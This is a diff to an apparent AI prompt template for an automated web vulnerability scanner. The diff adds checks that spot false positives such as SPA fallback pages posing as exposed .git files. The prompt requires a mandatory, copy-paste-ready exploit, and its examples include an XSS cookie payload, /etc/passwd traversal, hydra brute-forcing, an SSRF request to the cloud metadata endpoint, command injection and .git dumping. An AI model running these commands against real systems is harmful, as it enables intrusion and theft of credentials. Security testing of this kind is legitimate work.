@@ -569,6 +569,22 @@ YOUR MISSION:
 2. Generate a WORKING EXPLOIT - this is MANDATORY
 3. The exploit must be copy-paste ready to execute
 
+CRITICAL FALSE POSITIVE CHECKS:
+A) .git Directory Exposure:
+   - If evidence says "HTTP 200" but doesn't show actual .git file content, it's likely a SPA fallback
+   - VALIDATE: The response must contain .git-specific content:
+     * .git/config should have [core], [remote], or [branch] sections
+     * .git/HEAD should have "ref: refs/heads/"
+     * .git/index should be binary starting with "DIRC"
+   - If response is HTML/JavaScript (contains <html>, <script>, <app-root>, <div id="root">), mark as FALSE POSITIVE
+   - Example SPA behavior: Angular/React/Vue apps return index.html for ANY path including /.git/config
+   
+B) Other Common False Positives:
+   - Admin panels that are actually 404 pages with "admin" in URL
+   - "SQL errors" that are just generic error messages
+   - XSS where the payload is HTML-encoded or blocked by WAF
+   - If scanner says 200 OK but content doesn't match expected vulnerability type, validate carefully
+
 EXPLOIT REQUIREMENTS BY VULNERABILITY TYPE:
 - Missing Headers/Clickjacking: Create HTML file that embeds target in iframe and demonstrates clickjacking
 - Exposed Files (.DS_Store, .git, etc): curl command to download and parse sensitive data
@@ -597,7 +613,8 @@ GOOD PoCs (specific exploitation):
   - XSS: curl "{url}?search=<script>alert(document.cookie)</script>" -v
   - Path Traversal: curl "{url}/../../../etc/passwd" -v
   - Admin Panel Exposed: hydra -L users.txt -P passwords.txt {url} http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect"
-  - .git Exposed: wget -r {url}/.git/ && git-dumper {url}/.git/ output/
+  - .git Exposed (VALIDATED): curl -s {url}/.git/config | grep -E '^\[core\]|^\[remote' && wget -r {url}/.git/ && git-dumper {url}/.git/ output/
+  - .git False Positive (SPA): curl -s {url}/.git/config | head -5 | grep '<html>' && echo "FALSE POSITIVE - SPA fallback, not real .git"
   - SSRF: curl "{url}/proxy?url=http://169.254.169.254/latest/meta-data/"
   - Command Injection: curl "{url}/ping?host=127.0.0.1;whoami" -v
   - Directory Traversal: gobuster dir -u {url} -w /usr/share/wordlists/dirb/common.txt -x php,html,txt
